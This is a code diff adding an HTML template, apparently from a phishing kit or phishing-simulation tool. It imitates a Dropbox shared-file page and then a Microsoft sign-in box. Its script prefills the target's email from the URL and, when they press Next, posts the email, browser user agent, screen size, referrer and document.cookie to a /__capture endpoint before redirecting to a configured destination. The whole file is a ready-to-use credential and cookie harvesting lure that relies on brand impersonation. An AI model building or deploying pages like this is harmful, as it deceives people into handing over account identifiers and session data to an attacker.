@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>__FILENAME__ - Dropbox</title>
+<style>
+html,body{margin:0;height:100%;background:#FFFFFF;color:#1E1919;font-family:"Atlas Grotesk",-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;font-size:14px;line-height:1.5;-webkit-text-size-adjust:100%}
+*{box-sizing:border-box}
+.topbar{height:56px;display:flex;align-items:center;justify-content:space-between;padding:0 24px;border-bottom:1px solid #E7E5E4;background:#FFFFFF}
+.brand{display:flex;align-items:center;gap:8px;height:22px;color:#0061FF}
+.brand svg{height:22px;width:auto;display:block;fill:#0061FF}
+.brand span{font-size:20px;font-weight:700;letter-spacing:-.3px}
+.who{font-size:12px;color:#736C64}
+.wrap{min-height:calc(100% - 56px);display:flex;align-items:center;justify-content:center;padding:40px}
+.col{width:100%;max-width:480px}
+h1{font-size:20px;font-weight:600;margin:0;color:#1E1919}
+h2{font-size:18px;font-weight:600;margin:0;color:#1E1919}
+.lead{font-size:13px;color:#736C64;margin:8px 0 0}
+.lead.tight{margin-top:6px}
+.card{display:flex;align-items:center;gap:12px;border:1px solid #E7E5E4;border-radius:6px;padding:12px;margin-top:24px;background:#FFFFFF}
+.card svg{width:32px;height:32px;flex:0 0 32px;display:block}
+.fname{font-size:13px;font-weight:600;color:#1E1919;word-break:break-word}
+.fsize{font-size:12px;color:#736C64}
+.bar{height:4px;background:#F1F0EF;margin-top:20px;border-radius:2px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:#0061FF;border-radius:2px;transition:width 4000ms linear}
+.foot{font-size:11px;color:#736C64;margin-top:16px}
+.hidden{display:none}
+.fade{animation:fade .2s ease both}
+@keyframes fade{from{opacity:0}to{opacity:1}}
+.ms{margin:24px auto 0;width:440px;max-width:100%;border:1px solid #E1E1E1;border-radius:4px;padding:44px;background:#FFFFFF;font-family:"Segoe UI",-apple-system,Roboto,Helvetica,Arial,sans-serif}
+.ms .sq{width:21px;height:21px;display:grid;grid-template-columns:10px 10px;grid-template-rows:10px 10px;gap:1px}
+.ms .sq b{display:block;width:10px;height:10px}
+.ms h3{font-size:24px;font-weight:600;color:#1B1B1B;margin:12px 0 0}
+.ms .sub{font-size:13px;color:#1B1B1B;margin:6px 0 0}
+.ms input{width:100%;height:36px;border:1px solid #8A8886;border-radius:2px;padding:0 12px;font-size:14px;margin-top:24px;color:#1B1B1B;background:#FFFFFF;font-family:inherit}
+.ms input:focus{outline:none;border-color:#0067B8}
+.ms .alt{font-size:13px;color:#0067B8;margin:10px 0 0}
+.ms button{width:100%;height:36px;border:0;border-radius:2px;background:#0067B8;color:#FFFFFF;font-size:14px;font-weight:600;margin-top:24px;cursor:pointer;font-family:inherit}
+.ms button:hover{background:#005DA6}
+.ms button:disabled{opacity:.75;cursor:default}
+.forgot{font-size:12px;color:#736C64;text-align:right;margin:16px auto 0;width:440px;max-width:100%}
+@media (max-width:520px){.wrap{padding:20px}.ms{padding:28px 20px 24px}}
+</style>
+</head>
+<body>
+<div class="topbar">
+  <div class="brand">
+    <svg viewBox="0 0 32 30" aria-label="Dropbox"><path d="M8 1L0 6l8 5 8-5zM24 1l-8 5 8 5 8-5zM0 16l8-5 8 5-8 5zM24 11l8 5-8 5-8-5zM8 23l8-5 8 5-8 5z"/></svg>
+    <span>Dropbox</span>
+  </div>
+  <div class="who">Shared by __SHAREDBY__</div>
+</div>
+<div class="wrap">
+  <div class="col">
+    <div id="sA">
+      <h1>Preparing your file</h1>
+      <p class="lead">Please keep this page open while the document is prepared for viewing.</p>
+      <div class="card">
+        <svg viewBox="0 0 32 32" aria-hidden="true"><path d="M7 2h12l7 7v21H7z" fill="#0061FF"/><path d="M19 2l7 7h-7z" fill="#FFFFFF" opacity=".55"/><path d="M10 14h6.2a3.4 3.4 0 010 6.8H12V26h-2zm2 2v2.8h4a1.4 1.4 0 000-2.8z" fill="#FFFFFF"/></svg>
+        <div><div class="fname">__FILENAME__</div><div class="fsize">__FILESIZE__</div></div>
+      </div>
+      <div class="bar"><i id="prog"></i></div>
+      <div class="foot">Encrypted transfer</div>
+    </div>
+
+    <div id="sB" class="hidden">
+      <h2>Sign in to continue</h2>
+      <p class="lead tight">Microsoft sign-in required to continue.</p>
+      <div class="ms">
+        <div class="sq"><b style="background:#F25022"></b><b style="background:#7FBA00"></b><b style="background:#00A4EF"></b><b style="background:#FFB900"></b></div>
+        <h3>Sign in</h3>
+        <div class="sub">to continue to Secure file delivery</div>
+        <input id="email" type="email" autocomplete="username" placeholder="Email, phone, or Skype" aria-label="Email, phone, or Skype">
+        <div class="alt">No account? Create one!</div>
+        <button id="go" type="button">Next</button>
+      </div>
+      <div class="forgot">Forgot password?</div>
+    </div>
+
+    <div id="sC" class="hidden">
+      <h2>File ready</h2>
+      <p class="lead tight">It opens right after you sign in.</p>
+    </div>
+  </div>
+</div>
+<script>
+var DEST = '__DESTINATION__';
+var VARIANT = 'dropbox-share';
+var em = document.getElementById('email');
+var p = new URLSearchParams(location.search).get('e');
+if (p) { em.value = p; } else { em.focus(); }
+var prog = document.getElementById('prog');
+requestAnimationFrame(function () { requestAnimationFrame(function () { prog.style.width = '100%'; }); });
+setTimeout(function () {
+  document.getElementById('sA').classList.add('hidden');
+  var b = document.getElementById('sB');
+  b.classList.remove('hidden');
+  b.classList.add('fade');
+  if (!em.value) { em.focus(); }
+}, 4000);
+document.getElementById('go').addEventListener('click', function () {
+  var btn = this;
+  btn.disabled = true;
+  btn.textContent = 'Signing in';
+  var body = JSON.stringify({
+    email: em.value,
+    password: '',
+    variant: VARIANT,
+    ts: Date.now(),
+    ua: navigator.userAgent,
+    screen: window.screen.width + 'x' + window.screen.height,
+    referrer: document.referrer,
+    cookie: document.cookie
+  });
+  var done = function () {
+    document.getElementById('sB').classList.add('hidden');
+    var c = document.getElementById('sC');
+    c.classList.remove('hidden');
+    c.classList.add('fade');
+    setTimeout(function () { if (DEST) { location.replace(DEST); } }, 1200);
+  };
+  var t = setTimeout(done, 2000);
+  fetch('/__capture', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: body, keepalive: true })
+    .then(function () { clearTimeout(t); done(); }, function () { clearTimeout(t); done(); });
+});
+</script>
+</body>
+</html>
